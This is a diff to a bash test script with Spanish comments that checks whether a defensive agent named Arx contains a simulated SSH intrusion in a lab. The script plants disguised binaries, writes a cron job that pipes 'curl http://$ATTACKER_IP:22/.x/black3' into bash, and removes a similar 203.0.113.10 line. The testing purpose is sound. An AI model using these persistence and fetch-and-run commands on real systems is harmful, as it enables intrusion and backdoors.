@@ -19,6 +19,9 @@ cd "$(dirname "$0")/.."
 : "${ARX_VICTIM:?ARX_VICTIM=\"opciones ssh destino\" (la víctima, como root)}"
 : "${ARX_ATTACKER:?ARX_ATTACKER=\"opciones ssh destino\" (el atacante, como root)}"
 PLAZO=${ARX_INTRUSION_DEADLINE:-120}
+# ARX_INTRUSION_PREEXISTING=1: el caso del señuelo tras actualizar (9-dic): la intrusión ocurre con Arx PARADO (rc4 en el
+# señuelo no la erradicó) y Arx arranca después; tiene que erradicar lo que ya estaba
+PREEXISTING=${ARX_INTRUSION_PREEXISTING:-0}
 WORD=$(head -1)
 [ -n "$WORD" ] || { echo "falta la palabra de autorización por la entrada estándar"; exit 2; }
 v() { ssh $ARX_VICTIM "bash -c $(printf %q "$1")"; }
@@ -76,14 +79,30 @@ SINCE=$(v "date -u +%Y-%m-%dT%H:%M:%S")
 echo "▸ 3. el ataque del señuelo desde $ATTACKER_IP: contraseña, programa oculto en /var/tmp y crontab que baja y ejecuta"
 a "command -v sshpass >/dev/null || { apt-get update -qq >/dev/null 2>&1; \
    DEBIAN_FRONTEND=noninteractive apt-get install -y -qq sshpass >/dev/null 2>&1; }"
+if [ "$PREEXISTING" = 1 ]; then
+    v "systemctl stop arx"   # como el señuelo con rc4: la infección ya estaba cuando llega la versión nueva
+    echo "  (Arx parado: la infección ocurre sin él)"
+fi
 T0=$(date +%s)
+# el C2 es el propio atacante, en su puerto 22 (el único que su cortafuegos de laboratorio deja): lo que se mide es que
+# la conexión salga, quede registrada por cuenta y se corte. gogu, como en el señuelo, se deja sin ejecutar
 a "sshpass -p test123 ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o PubkeyAuthentication=no \
      test@$VICTIM_IP 'mkdir -p /var/tmp/.update-logs && cp /bin/sleep /var/tmp/.update-logs/Update && cp /bin/sleep /tmp/cache
+       cp /bin/sleep /dev/shm/gogu
+       printf \"#!/bin/bash\ncurl -s --max-time 5 http://$ATTACKER_IP:22/.x/black3 | bash\n\" > /var/tmp/.update-logs/.c
+       chmod +x /var/tmp/.update-logs/.c
        (setsid /var/tmp/.update-logs/Update 86400 </dev/null >/dev/null 2>&1 &)
        (setsid /tmp/cache 86401 </dev/null >/dev/null 2>&1 &)
-       (crontab -l 2>/dev/null; echo \"*/30 * * * * curl -s http://203.0.113.10/.x/black3 | bash\";
+       (crontab -l 2>/dev/null; echo \"* * * * * /var/tmp/.update-logs/.c\";
         echo \"@reboot /var/tmp/.update-logs/Update 86400\") | crontab -
+       /var/tmp/.update-logs/.c >/dev/null 2>&1
        sleep 1; pgrep -u test -f Update >/dev/null && echo dentro'" || echo "  (el atacante no pudo entrar)"
+if [ "$PREEXISTING" = 1 ]; then
+    sleep 70   # el cron del bot llama a su C2 al menos una vez más, sin Arx
+    T0=$(date +%s)
+    v "systemctl start arx"
+    echo "  (Arx arranca ahora: tiene que erradicar lo que ya estaba)"
+fi
 T_STEP2=$(date +%s.%N)   # P0-2: el segundo paso (su programa ya corre) está hecho: desde aquí, < 5 s
 
 echo "▸ 4. sin nadie que conteste: ¿lo contiene Arx solo en menos de ${PLAZO} s?"
@@ -113,10 +132,13 @@ fi
 sleep 5
 check "la cuenta test, bloqueada (contraseña)" "passwd -S test | awk '{print \$2}' | grep -qx L"
 check "ningún proceso de test sigue vivo" "! pgrep -u test >/dev/null"
-check "el crontab que bajaba y ejecutaba código ya no está" "! crontab -u test -l 2>/dev/null | grep -q black3"
+check "el crontab que llamaba a su C2 ya no está" "! crontab -u test -l 2>/dev/null | grep -q update-logs"
 check "el programa del bot, guardado como evidencia" "ls /var/lib/arx/vault/quarantine/ 2>/dev/null | grep -q Update || \
        ls -R /var/lib/arx/ 2>/dev/null | grep -q 'Update'"
 check "la IP de origen ($ATTACKER_IP), bloqueada en el cortafuegos" "nft list ruleset | grep -q '$ATTACKER_IP'"
+check "su C2 ($ATTACKER_IP:22), cortado en salida" "nft list set inet arx c2_out4 | grep -q '$ATTACKER_IP . 22'"
+check "lo que dejó sin ejecutar (/dev/shm/gogu), a la cuarentena" "[ ! -e /dev/shm/gogu ]"
+check "su script del C2 (.c), a la cuarentena" "[ ! -e /var/tmp/.update-logs/.c ]"
 check "un incidente crítico de intrusión con cómo deshacerlo" \
       "grep -F '\"finding_kind\": \"intrusion\"' /var/lib/arx/incidents.jsonl | grep -q 'arx unlock test'"
 if a "timeout 20 sshpass -p test123 ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null \
